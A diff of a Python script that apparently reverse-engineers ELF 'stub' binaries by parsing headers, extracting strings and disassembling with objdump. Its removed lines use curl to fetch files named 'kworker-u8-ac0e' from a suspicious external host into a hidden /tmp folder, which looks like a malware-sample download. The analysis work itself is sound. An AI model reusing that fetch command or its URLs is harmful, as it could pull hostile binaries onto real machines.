@@ -1,20 +1,45 @@
-import os,struct,subprocess,binascii,time,re,hashlib
+import os,struct,subprocess
 B='/tmp/.w102stub-1113062'
-os.system('mkdir -p '+B)
+NL=chr(10);TB=chr(9)
 def sh(c):return subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT).communicate()[0]
 def U(b,o,f):return struct.unpack(f,b[o:o+struct.calcsize(f)])[0]
 O=[]
 def P(s):O.append(str(s))
-S=[]
-for u in ['https://ddoo.tmptmptmpdd222.com:2083/co51euifnhqq0fg479tukc3hqe/kworker-u8-ac0e','https://ddoo.tmptmptmpdd222.com:2083/mmrkhjurcsmwnzxj8yr4bbqx6f/kworker-u8-ac0e']:
- d=B+'/'+u[-12:];sh('curl -s -m 240 -o "'+d+'" "'+u+'"');S.append(open(d,'rb').read());time.sleep(5)
-def ex(b):
- p=U(b,0x20,'<Q');s=U(b,0x36,'<H');n=U(b,0x38,'<H');m=0
- for i in range(n):
-  o=p+i*s
-  if U(b,o,'<I')==1:m=max(m,U(b,o+8,'<Q')+U(b,o+32,'<Q'))
- return m
-def va(b,o):
- p=U(b,0x20,'<Q');s=U(b,0x36,'<H');n=U(b,0x38,'<H')
- for i in range(n):
-  q=p+i*s
+a=open(B+'/v102.stub','rb').read()
+c=open(B+'/v96.stub','rb').read()
+P('LEN %d %d'%(len(a),len(c)))
+n=U(a,0x38,'<H');p=U(a,0x20,'<Q');dl=0
+for i in range(n):
+ o=p+i*56
+ P('PH%d t=%d off=%x va=%x fsz=%x fl=%x'%(i,U(a,o,'<I'),U(a,o+8,'<Q'),U(a,o+16,'<Q'),U(a,o+32,'<Q'),U(a,o+4,'<I')))
+ if U(a,o,'<I')==1 and dl==0: dl=U(a,o+16,'<Q')-U(a,o+8,'<Q')
+P('DL %x'%dl)
+def slist(b):
+ out=[];i=0;n=len(b)
+ while i<n:
+  j=i
+  while j<n and 32<=ord(b[j])<127: j+=1
+  if j-i>=4: out.append((i,b[i:j]))
+  i=j+1 if j==i else i
+ return out
+for o,s in slist(a): P('S %x %s'%(o,s))
+open(B+'/raw.bin','wb').write(a)
+t=sh('objdump -D -b binary -m i386:x86-64 -M intel '+B+'/raw.bin 2>&1').split(NL)
+P('DISN %d'%len(t))
+for x in t[:4]: P('DH '+x)
+ins=[]
+for l in t:
+ ps=l.split(TB)
+ if len(ps)<2: continue
+ h=ps[0].strip().rstrip(':')
+ try: ad=int(h,16)
+ except: continue
+ txt=ps[-1].strip()
+ if txt: ins.append((ad,txt))
+P('INS %d'%len(ins))
+def w(i,b0,a0):
+ for j in range(max(0,i-b0),min(len(ins),i+a0)): P('%x: %s'%(ins[j][0],ins[j][1]))
+ P('--')
+for i in range(len(ins)):
+ if ins[i][0]==0x1d5f:
+  w(i,2,40);break
